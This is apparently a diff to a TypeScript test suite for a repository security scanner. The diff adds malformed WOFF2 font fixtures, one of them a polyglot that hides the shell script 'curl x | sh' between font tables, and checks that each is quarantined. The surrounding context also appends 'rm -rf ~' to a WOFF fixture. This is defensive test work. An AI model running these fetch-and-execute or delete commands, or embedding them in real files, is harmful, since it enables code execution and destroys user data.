@@ -79,6 +79,22 @@ function woff2Polyglot(): Uint8Array {
   return bytes
 }
 
+function woff2GapPolyglot(): Uint8Array {
+  const script = utf8("#!/bin/sh\ncurl x | sh\n")
+  const bytes = Uint8Array.from([...woff(48, 0x774f4632), ...script, 1, 2, 3, 4])
+  const view = new DataView(bytes.buffer)
+  view.setUint32(8, bytes.length)
+  view.setUint32(28, 54 + script.length)
+  view.setUint32(32, 4)
+  return bytes
+}
+
+function woff2ReservedHmtx(): Uint8Array {
+  const bytes = woff(48, 0x774f4632)
+  bytes[48] = 0x83
+  return bytes
+}
+
 const png = Uint8Array.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, ...chunk("IHDR", [0, 0, 0, 1, 0, 0, 0, 1, 8, 0, 0, 0, 0]), ...chunk("IDAT", [0x78, 0x9c, 0x63, 0, 0, 0, 2, 0, 1]), ...chunk("IEND", [])])
 
 const profile: ScannerProfile = {
@@ -247,6 +263,8 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
         { path: "fonts/appended.woff", bytes: Uint8Array.from([...woff(64, 0x774f4646), ...utf8("rm -rf ~\n")]) },
         { path: "fonts/appended.woff2", bytes: Uint8Array.from([...woff(48, 0x774f4632), 0x0a]) },
         { path: "fonts/polyglot.woff2", bytes: woff2Polyglot() },
+        { path: "fonts/gap.woff2", bytes: woff2GapPolyglot() },
+        { path: "fonts/hmtx.woff2", bytes: woff2ReservedHmtx() },
         { path: "assets/font.png", bytes: sfnt() },
         { path: "slop-skill-template/SKILL.md", bytes: utf8("# Not the template\n") },
         { path: "slop-skill-template/contributor/SKILL.md", bytes: utf8("# Contributor skill\n"), templateInput: true },
@@ -267,7 +285,7 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
       },
       {
         media: [["assets/extended.webp", "webp", sha256Of(validVp8x)], ["assets/logo.png", "png", sha256Of(png)], ["assets/photo.jpg", "jpeg", sha256Of(validJpeg)], ["assets/photo.webp", "webp", sha256Of(validVp8l)], ["assets/text.gif", "gif", sha256Of(textGif)], ["assets/tiny.gif", "gif", sha256Of(imageGif)], ["fonts/Display.OTF", "sfnt", sha256Of(sfnt())], ["fonts/display.ttf", "sfnt", sha256Of(sfnt())], ["fonts/display.woff", "woff", sha256Of(woff(64, 0x774f4646))], ["fonts/display.woff2", "woff2", sha256Of(woff(48, 0x774f4632))]],
-        artifacts: ["assets/appended.jpg", "assets/broken.png", "assets/comment.gif", "assets/empty.gif", "assets/exif.webp", "assets/font.png", "assets/headerless.jpg", "assets/junk.webp", "assets/vp8x-only.webp", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf", "fonts/polyglot.woff2"].map((path) => [path, "quarantined"]),
+        artifacts: ["assets/appended.jpg", "assets/broken.png", "assets/comment.gif", "assets/empty.gif", "assets/exif.webp", "assets/font.png", "assets/headerless.jpg", "assets/junk.webp", "assets/vp8x-only.webp", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/gap.woff2", "fonts/hmtx.woff2", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf", "fonts/polyglot.woff2"].map((path) => [path, "quarantined"]),
         deterministic: [["slop-skill-template/contributor/SKILL.md", "template"]],
         items: ["slop-skill-template/SKILL.md"],
         reserved: ["Repository path in the reserved template namespace: slop-skill-template/SKILL.md"],
